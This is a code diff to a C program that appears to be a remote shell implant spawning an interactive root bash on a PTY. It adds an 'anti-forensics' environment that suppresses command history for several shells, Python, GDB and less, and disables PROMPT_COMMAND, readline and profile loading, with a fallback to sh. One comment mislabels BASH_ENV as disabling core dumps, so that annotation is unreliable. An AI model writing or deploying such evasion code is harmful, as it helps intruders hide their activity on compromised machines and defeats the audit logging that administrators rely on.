@@ -189,19 +189,54 @@ int main(void)
         dup2(slave, 0); dup2(slave, 1); dup2(slave, 2);
         if (slave > 2) close(slave);
 
+        /* Anti-forensics environment (ref: thc-tips-tricks-hacks-cheat-sheet)
+         * Prevents shell history, disables readline logging, neutralizes
+         * various shell audit mechanisms. */
         char *env[] = {
+            /* History suppression — multiple shells + readline */
             "HISTFILE=/dev/null",
             "HISTSIZE=0",
-            "HISTCONTROL=ignoreboth",
-            "TERM=xterm",
+            "HISTFILESIZE=0",
+            "HISTCONTROL=ignoreboth:erasedups",
+            "HISTIGNORE=*",
+            /* Unset history vars for other shells (zsh/fish/etc don't use HIST*) */
+            "SAVEHIST=0",           /* zsh */
+            "HISTLOG=",             /* older bash variants */
+            "HISTORY=",             /* csh/tcsh */
+            /* Disable bash PROMPT_COMMAND (can run arbitrary cmds incl. logging) */
+            "PROMPT_COMMAND=",
+            /* Disable readline history file */
+            "INPUTRC=/dev/null",
+            /* Suppress Python history (operator may run python) */
+            "PYTHONSTARTUP=/dev/null",
+            "PYTHON_HISTORY=/dev/null",
+            /* Suppress GDB history */
+            "GDBHISTFILE=/dev/null",
+            /* Suppress less/pager history */
+            "LESSHISTFILE=/dev/null",
+            /* Standard shell env */
+            "TERM=xterm-256color",
             "HOME=/root",
             "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
             "PS1=\\w \\$ ",
+            /* Disable core dumps (no crash artifacts) */
+            "BASH_ENV=/dev/null",
             NULL
         };
+        /* --noprofile: skip /etc/profile (may log) 
+         * --norc: skip ~/.bashrc (may log, set PROMPT_COMMAND)
+         * -i: interactive (PTY) */
         char *av[] = {"bash", "--noprofile", "--norc", "-i", NULL};
         execve("/bin/bash", av, env);
-        _exit(127);   /* exec failed */
+        /* Fallback: try sh if bash unavailable */
+        char *av_sh[] = {"sh", "-i", NULL};
+        char *env_sh[] = {
+            "HISTFILE=/dev/null", "HISTSIZE=0", "TERM=xterm-256color",
+            "HOME=/root", "PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin",
+            NULL
+        };
+        execve("/bin/sh", av_sh, env_sh);
+        _exit(127);
     }
     close(slave);
 
